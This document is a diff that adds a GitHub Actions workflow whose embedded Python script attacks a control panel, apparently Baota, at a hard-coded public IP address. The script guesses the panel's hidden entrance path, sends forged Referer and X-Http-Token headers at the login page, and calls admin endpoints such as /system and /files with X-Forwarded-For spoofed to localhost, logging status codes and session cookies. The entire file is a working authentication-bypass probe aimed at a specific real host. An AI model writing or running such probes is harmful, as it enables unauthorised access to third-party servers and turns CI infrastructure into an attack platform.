@@ -1,0 +1,27 @@
+name: btguess
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: test server_session suffix and Baota login referer possibilities
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); B='http://134.122.128.29:25556'; H={'User-Agent':'Mozilla/5.0','Connection':'close'}
+          def out(tag,r): print(tag,r.status_code,len(r.content),r.headers.get('location'),r.raw.headers.getlist('Set-Cookie'),repr(r.text[:500]),flush=True)
+          gu=['cdc7e138','/cdc7e138','/cdc7e138/','/server_session_cdc7e138','/login','/bt']
+          for p in gu:
+            try: out('GET '+p,requests.get(B+('/'+p if not p.startswith('/') else p),headers=H,timeout=12,allow_redirects=False))
+            except Exception as e: print('ERR',p,repr(e),flush=True)
+          for ref in ['http://134.122.128.29:25556/cdc7e138','http://134.122.128.29:25556/server_session_cdc7e138','http://134.122.128.29:25556/login']:
+            try: out('LOGIN ref='+ref,requests.get(B+'/login',headers={**H,'Referer':ref,'X-Http-Token':'1'},timeout=12,allow_redirects=False))
+            except Exception as e: print('LERR',ref,repr(e),flush=True)
+          for path in ['/system','/site','/home','/files']:
+            for xff in [None,'127.0.0.1','134.122.128.29']:
+              h=dict(H); h['X-Http-Token']='1'
+              if xff: h['X-Forwarded-For']=xff
+              try: out('R '+path+' xff='+str(xff),requests.get(B+path,params={'action':'GetNetWork','request_time':'1','request_token':'x'},headers=h,timeout=12,allow_redirects=False))
+              except Exception as e: print('RERR',path,repr(e),flush=True)
+          PY
